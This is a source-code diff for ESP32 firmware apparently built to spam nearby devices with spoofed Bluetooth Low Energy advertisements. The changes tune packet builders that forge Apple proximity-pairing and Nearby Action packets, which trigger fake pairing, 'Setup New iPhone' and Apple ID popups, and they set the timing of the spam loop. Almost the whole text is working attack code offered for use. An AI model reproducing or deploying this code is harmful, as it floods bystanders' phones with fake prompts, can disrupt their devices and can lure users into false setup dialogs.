@@ -232,11 +232,10 @@ static void publish_payload(const char *name)
 
 static int build_apple_proximity_pair(uint8_t *out, char *name, size_t name_len)
 {
-    static const uint8_t prefixes[] = {0x07, 0x01, 0x05};
-    const uint32_t pos = s_pp_pos++;
-    const apple_model_t *m = &s_apple_models[pos % BLE_APPLE_COUNT];
-    const uint8_t prefix = prefixes[(pos / BLE_APPLE_COUNT) % 3];
-    const uint8_t color = m->colors[(pos / (3 * BLE_APPLE_COUNT)) % m->color_count];
+    const uint32_t mi = esp_random() % BLE_APPLE_COUNT;
+    const apple_model_t *m = &s_apple_models[mi];
+    const uint8_t color = m->colors[esp_random() % m->color_count];
+    const uint8_t prefix = (m->device_id == 0x0055 || m->device_id == 0x0030) ? 0x05 : 0x01;
 
     out[0] = 0x1e;
     out[1] = 0xff;
@@ -248,7 +247,9 @@ static int build_apple_proximity_pair(uint8_t *out, char *name, size_t name_len)
     out[7] = (uint8_t)(m->device_id >> 8);
     out[8] = (uint8_t)(m->device_id & 0xff);
     out[9] = 0x55;
-    esp_fill_random(&out[10], 3);
+    out[10] = (uint8_t)(((esp_random() % 10) << 4) + (esp_random() % 10));
+    out[11] = (uint8_t)(((esp_random() % 8) << 4) + (esp_random() % 10));
+    out[12] = (uint8_t)(esp_random() % 256);
     out[13] = color;
     out[14] = 0x00;
     esp_fill_random(&out[15], 16);
@@ -287,57 +288,51 @@ typedef struct {
 
 static const apple_action_t s_apple_actions[] = {
     {0x13, "AppleTV AutoFill"},
+    {0x24, "Apple Vision Pro"},
+    {0x05, "Apple Watch"},
     {0x27, "AppleTV Connecting"},
     {0x20, "Join This AppleTV?"},
     {0x19, "AppleTV Audio Sync"},
     {0x1e, "TV Color Balance"},
     {0x09, "Setup New iPhone"},
+    {0x2f, "Connect to Device"},
     {0x02, "Transfer Number"},
     {0x0b, "HomePod Setup"},
     {0x01, "Setup New AppleTV"},
     {0x06, "Pair AppleTV"},
     {0x0d, "HomeKit AppleTV"},
     {0x2b, "AppleID for AppleTV?"},
-    {0x05, "Apple Watch"},
-    {0x24, "Apple Vision Pro"},
-    {0x2f, "Connect to Device"},
-    {0x21, "Software Update"},
-    {0x0e, "AppleTV Keyboard"},
-    {0x0c, "Audio Sync"},
-    {0x47, "HomePod Setup"},
 };
 
 static const apple_action_t s_popup_actions[] = {
     {0x13, "AppleTV AutoFill"},
+    {0x24, "Apple Vision Pro"},
+    {0x05, "Apple Watch"},
     {0x27, "AppleTV Connecting"},
     {0x20, "Join This AppleTV?"},
     {0x19, "AppleTV Audio Sync"},
     {0x1e, "TV Color Balance"},
+    {0x09, "Setup New iPhone"},
+    {0x2f, "Connect to Device"},
+    {0x02, "Transfer Number"},
     {0x0b, "HomePod Setup"},
     {0x01, "Setup New AppleTV"},
     {0x06, "Pair AppleTV"},
     {0x0d, "HomeKit AppleTV"},
     {0x2b, "AppleID for AppleTV?"},
-    {0x05, "Apple Watch"},
-    {0x24, "Apple Vision Pro"},
-    {0x2f, "Connect to Device"},
-    {0x21, "Software Update"},
-    {0x0e, "AppleTV Keyboard"},
-    {0x0c, "Audio Sync"},
-    {0x47, "HomePod Setup"},
 };
 
 static int build_action_payload(const apple_action_t *actions, size_t count,
                                 uint8_t *out, char *name, size_t name_len)
 {
-    static const uint8_t flag_variants[] = {0xc0, 0xbf, 0x40};
-    const uint32_t pos = s_action_pos++;
-    const uint32_t idx = pos % (uint32_t)count;
-    const uint8_t flags = flag_variants[(pos / (uint32_t)count) %
-                                        (sizeof(flag_variants) / sizeof(flag_variants[0]))];
-
-    return build_nearby_action_packet(actions[idx].code, flags, actions[idx].label,
-                                      out, name, name_len);
+    const apple_action_t *a = &actions[esp_random() % count];
+    uint8_t flags = 0xc0;
+    if (a->code == 0x20 && (esp_random() & 1)) {
+        flags = 0xbf;
+    } else if (a->code == 0x09 && (esp_random() & 1)) {
+        flags = 0x40;
+    }
+    return build_nearby_action_packet(a->code, flags, a->label, out, name, name_len);
 }
 
 static int build_apple_nearby_action(uint8_t *out, char *name, size_t name_len)
@@ -354,10 +349,7 @@ static int build_iphone_payload(uint8_t *out, char *name, size_t name_len)
 
 static int build_apple_payload(uint8_t *out, char *name, size_t name_len)
 {
-    if ((s_apple_mix++ % 4) == 3) {
-        return build_apple_proximity_pair(out, name, name_len);
-    }
-    return build_apple_nearby_action(out, name, name_len);
+    return build_apple_proximity_pair(out, name, name_len);
 }
 
 static int build_fastpair_payload(ble_spam_mode_t mode, uint8_t *out, char *name, size_t name_len)
@@ -582,7 +574,7 @@ static void spam_task(void *arg)
         uint32_t dwell_ms = BLE_PAYLOAD_MS;
         if (targeted || s_mode == BLE_MODE_APPLE || s_mode == BLE_MODE_IPHONE) {
             dwell_ms = 400;
-        } else if (s_mode == BLE_MODE_ANDROID || s_mode == BLE_MODE_AUTO) {
+        } else if (s_mode == BLE_MODE_ANDROID) {
             dwell_ms = 100;
         }
         vTaskDelay(pdMS_TO_TICKS(dwell_ms));
